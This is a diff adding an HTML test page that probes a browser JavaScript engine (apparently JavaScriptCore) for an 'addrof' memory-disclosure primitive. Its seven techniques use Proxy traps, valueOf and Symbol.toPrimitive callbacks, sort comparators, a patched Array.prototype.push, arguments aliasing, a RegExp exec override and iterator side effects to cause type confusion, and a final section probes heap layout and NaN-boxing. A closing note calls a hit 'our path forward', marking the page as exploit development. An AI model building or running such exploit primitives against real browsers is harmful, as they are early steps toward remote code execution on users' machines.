@@ -1,0 +1,346 @@
+<!DOCTYPE html>
+<html><head><title>v106 addrof+heap</title>
+<style>body{background:#000;color:#0f0;font:11px monospace;white-space:pre-wrap;word-break:break-all}</style>
+</head><body>
+<div id="out"></div>
+<script>
+var o = document.getElementById('out');
+var l = '';
+function p(s) { l += s + '\n'; o.textContent = l; }
+p('BUILD:v106 addrof techniques + heap layout probe');
+
+// Helpers
+var f64buf = new ArrayBuffer(8);
+var f64 = new Float64Array(f64buf);
+var u32 = new Uint32Array(f64buf);
+var u8 = new Uint8Array(f64buf);
+
+function hex(lo, hi) {
+  function h8(v) { return ('00000000' + (v >>> 0).toString(16)).slice(-8); }
+  return '0x' + h8(hi) + h8(lo);
+}
+
+function f2i(val) {
+  f64[0] = val;
+  return [u32[0], u32[1]];
+}
+
+function i2f(lo, hi) {
+  u32[0] = lo;
+  u32[1] = hi;
+  return f64[0];
+}
+
+// ============================================
+// T1: addrof technique 1 — Proxy set on double array
+// ============================================
+p('');
+p('=== T1: Proxy set addrof ===');
+var addrof_t1 = null;
+(function() {
+  try {
+    // Create array in ContiguousDouble mode
+    var victim = [];
+    for (var i = 0; i < 16; i++) victim.push(1.1 + i);
+
+    var proxy = new Proxy(victim, {
+      set: function(target, prop, value) {
+        target[prop] = value;
+        return true;
+      }
+    });
+
+    var testObj = {marker: 0xCAFEBABE};
+    proxy[0] = testObj;
+
+    var bits = f2i(victim[0]);
+    var addr = hex(bits[0], bits[1]);
+
+    // Check if we got a pointer (not 1.1 and not NaN)
+    if (victim[0] !== 1.1 && isFinite(victim[0]) && victim[0] !== 0) {
+      p('T1: POTENTIAL addrof! val=' + victim[0] + ' bits=' + addr);
+      if (bits[1] > 0 && bits[1] < 0x7FFF0000) {
+        p('T1: looks like a POINTER!');
+        addrof_t1 = function(obj) {
+          proxy[0] = obj;
+          var b = f2i(victim[0]);
+          victim[0] = 1.1; // restore
+          return b;
+        };
+      }
+    } else if (typeof victim[0] === 'object') {
+      p('T1: array converted to Object mode (not useful)');
+    } else {
+      p('T1: val=' + victim[0] + ' type=' + typeof victim[0] + ' bits=' + addr);
+    }
+  } catch(e) { p('T1 err: ' + e.message.substring(0,60)); }
+})();
+
+// ============================================
+// T2: addrof technique 2 — valueOf TOCTOU
+// ============================================
+p('');
+p('=== T2: valueOf TOCTOU addrof ===');
+var addrof_t2 = null;
+(function() {
+  try {
+    var victim2 = [1.1, 2.2, 3.3, 4.4];
+    var testObj2 = {marker: 0xDEADBEEF};
+
+    var evil = {
+      valueOf: function() {
+        victim2[0] = testObj2;
+        return 0;
+      }
+    };
+
+    // Trigger valueOf during comparison/coercion
+    victim2.indexOf(evil);
+
+    var bits = f2i(victim2[0]);
+    if (typeof victim2[0] !== 'object' && victim2[0] !== 1.1) {
+      p('T2: POTENTIAL addrof! val=' + victim2[0] + ' bits=' + hex(bits[0], bits[1]));
+      addrof_t2 = function(obj) {
+        evil.valueOf = function() { victim2[0] = obj; return 0; };
+        victim2[0] = 1.1;
+        victim2.indexOf(evil);
+        var b = f2i(victim2[0]);
+        victim2[0] = 1.1;
+        return b;
+      };
+    } else {
+      p('T2: val=' + victim2[0] + ' type=' + typeof victim2[0]);
+    }
+  } catch(e) { p('T2 err: ' + e.message.substring(0,60)); }
+})();
+
+// ============================================
+// T3: addrof technique 3 — Symbol.toPrimitive on comparison
+// ============================================
+p('');
+p('=== T3: Symbol.toPrimitive addrof ===');
+var addrof_t3 = null;
+(function() {
+  try {
+    var victim3 = [1.1, 2.2, 3.3];
+    var testObj3 = {x: 42};
+
+    var trigger = {};
+    trigger[Symbol.toPrimitive] = function(hint) {
+      victim3[0] = testObj3;
+      return 1.1;
+    };
+
+    // Various operations that trigger toPrimitive
+    // 1. Array includes with toPrimitive
+    victim3.includes(trigger);
+
+    var bits = f2i(victim3[0]);
+    if (typeof victim3[0] !== 'object' && victim3[0] !== 1.1) {
+      p('T3: POTENTIAL addrof via includes! val=' + victim3[0]);
+    } else {
+      p('T3a: includes — type=' + typeof victim3[0]);
+    }
+
+    // Reset and try sort
+    victim3 = [1.1, 2.2, 3.3];
+    victim3.sort(function(a, b) {
+      victim3[0] = testObj3;
+      return a - b;
+    });
+    bits = f2i(victim3[0]);
+    if (typeof victim3[0] !== 'object' && victim3[0] !== 1.1) {
+      p('T3b: POTENTIAL addrof via sort! val=' + victim3[0]);
+    } else {
+      p('T3b: sort — type=' + typeof victim3[0]);
+    }
+  } catch(e) { p('T3 err: ' + e.message.substring(0,60)); }
+})();
+
+// ============================================
+// T4: addrof technique 4 — Reflect.apply confusion
+// ============================================
+p('');
+p('=== T4: Reflect addrof ===');
+(function() {
+  try {
+    var victim4 = [1.1, 2.2, 3.3, 4.4, 5.5, 6.6, 7.7, 8.8];
+    var testObj4 = {y: 99};
+
+    // Try using Array.prototype.push through Reflect
+    var origPush = Array.prototype.push;
+    var pushCount = 0;
+    Array.prototype.push = function(val) {
+      if (pushCount === 0) {
+        // During push, modify the array
+        this[0] = testObj4;
+      }
+      pushCount++;
+      return origPush.call(this, val);
+    };
+    victim4.push(9.9);
+    Array.prototype.push = origPush;
+
+    var bits = f2i(victim4[0]);
+    if (typeof victim4[0] !== 'object' && victim4[0] !== 1.1) {
+      p('T4: POTENTIAL addrof via push! val=' + victim4[0] + ' bits=' + hex(bits[0], bits[1]));
+    } else {
+      p('T4: type=' + typeof victim4[0]);
+    }
+  } catch(e) { p('T4 err: ' + e.message.substring(0,60)); }
+})();
+
+// ============================================
+// T5: addrof technique 5 — arguments aliasing
+// ============================================
+p('');
+p('=== T5: arguments addrof ===');
+(function() {
+  try {
+    function test(a) {
+      var args = arguments;
+      // args[0] aliases 'a' in sloppy mode
+      var arr = [a]; // array with 'a' (a double)
+      args[0] = {z: 77}; // change 'a' via arguments — might confuse array
+      var bits = f2i(arr[0]);
+      if (typeof arr[0] !== 'object' && arr[0] !== 1.1) {
+        p('T5: POTENTIAL addrof via arguments! val=' + arr[0] + ' bits=' + hex(bits[0], bits[1]));
+      } else {
+        p('T5: type=' + typeof arr[0] + ' val=' + arr[0]);
+      }
+    }
+    test(1.1);
+  } catch(e) { p('T5 err: ' + e.message.substring(0,60)); }
+})();
+
+// ============================================
+// T6: addrof technique 6 — Proxy on RegExp + lastIndex
+// ============================================
+p('');
+p('=== T6: RegExp Proxy addrof ===');
+(function() {
+  try {
+    var victim6 = [1.1, 2.2, 3.3];
+    var testObj6 = {w: 123};
+
+    var re = /x/g;
+    var origExec = RegExp.prototype.exec;
+    re.exec = function(str) {
+      victim6[0] = testObj6;
+      return null;
+    };
+    'xxx'.replace(re, 'y');
+
+    var bits = f2i(victim6[0]);
+    if (typeof victim6[0] !== 'object') {
+      p('T6: POTENTIAL addrof via RegExp! val=' + victim6[0]);
+    } else {
+      p('T6: type=' + typeof victim6[0]);
+    }
+  } catch(e) { p('T6 err: ' + e.message.substring(0,60)); }
+})();
+
+// ============================================
+// T7: addrof technique 7 — Array.from with custom iterator + side effects
+// ============================================
+p('');
+p('=== T7: Array.from iterator addrof ===');
+(function() {
+  try {
+    var victim7 = [1.1, 2.2, 3.3, 4.4, 5.5];
+    var testObj7 = {q: 456};
+    var readBack = [];
+
+    var iterable = {
+      [Symbol.iterator]: function() {
+        var idx = 0;
+        return {
+          next: function() {
+            if (idx === 2) victim7[0] = testObj7;
+            if (idx >= 5) return {done: true};
+            readBack.push(typeof victim7[0]);
+            return {value: victim7[idx++], done: false};
+          }
+        };
+      }
+    };
+    var result = Array.from(iterable);
+
+    var bits = f2i(victim7[0]);
+    p('T7: victim7[0] type=' + typeof victim7[0]);
+    p('T7: readBack types=' + readBack.join(','));
+    if (result[2] !== undefined && typeof result[2] !== 'object') {
+      var rbits = f2i(result[2]);
+      p('T7: result[2] = ' + result[2] + ' bits=' + hex(rbits[0], rbits[1]));
+    }
+  } catch(e) { p('T7 err: ' + e.message.substring(0,60)); }
+})();
+
+// ============================================
+// T8: Check JSC object layout info
+// ============================================
+p('');
+p('=== T8: JSC layout info ===');
+(function() {
+  // Check ArrayBuffer backing store vs JSObject addresses
+  // by looking at address ranges
+
+  // Determine sizeof pointers
+  p('T8: ArrayBuffer max size test');
+  try {
+    var maxAB = null;
+    var sizes = [0x1000, 0x10000, 0x100000, 0x1000000, 0x10000000];
+    for (var i = 0; i < sizes.length; i++) {
+      try {
+        var test = new ArrayBuffer(sizes[i]);
+        maxAB = sizes[i];
+      } catch(e) { break; }
+    }
+    p('T8: largest AB = ' + (maxAB ? (maxAB/1024/1024).toFixed(1) + 'MB' : 'unknown'));
+  } catch(e) { p('T8 size err: ' + e.message.substring(0,60)); }
+
+  // Check if typed arrays share buffer
+  try {
+    var ab1 = new ArrayBuffer(8);
+    var f1 = new Float64Array(ab1);
+    var u1 = new Uint32Array(ab1);
+    f1[0] = i2f(0xDEADBEEF, 0xCAFEBABE);
+    p('T8: shared buffer test: u32[0]=' + ('0x' + u1[0].toString(16)) + ' u32[1]=' + ('0x' + u1[1].toString(16)));
+  } catch(e) { p('T8 share err: ' + e.message.substring(0,60)); }
+
+  // NaN-boxing detection
+  try {
+    var arr = [1.1];
+    arr.push({});
+    // Array is now in ContiguousObject mode
+    // Read element types
+    p('T8: array mode after push(obj): [0]=' + typeof arr[0] + '=' + arr[0] + ' [1]=' + typeof arr[1]);
+  } catch(e) {}
+
+  // Check double encoding
+  try {
+    var arr2 = [1.1];
+    var bits = f2i(1.1);
+    p('T8: 1.1 bits = ' + hex(bits[0], bits[1]));
+    bits = f2i(-1.1);
+    p('T8: -1.1 bits = ' + hex(bits[0], bits[1]));
+    bits = f2i(0);
+    p('T8: 0 bits = ' + hex(bits[0], bits[1]));
+    bits = f2i(NaN);
+    p('T8: NaN bits = ' + hex(bits[0], bits[1]));
+    bits = f2i(undefined);
+    p('T8: undefined bits = ' + hex(bits[0], bits[1]));
+    bits = f2i(null);
+    p('T8: null bits = ' + hex(bits[0], bits[1]));
+    bits = f2i(true);
+    p('T8: true bits = ' + hex(bits[0], bits[1]));
+    bits = f2i(false);
+    p('T8: false bits = ' + hex(bits[0], bits[1]));
+  } catch(e) {}
+})();
+
+p('');
+p('=== ALL DONE ===');
+p('NOTE: If any technique shows "POTENTIAL addrof", that is our path forward.');
+p('If all show "type=object", the array mode conversion is blocking us.');
+</script></body></html>
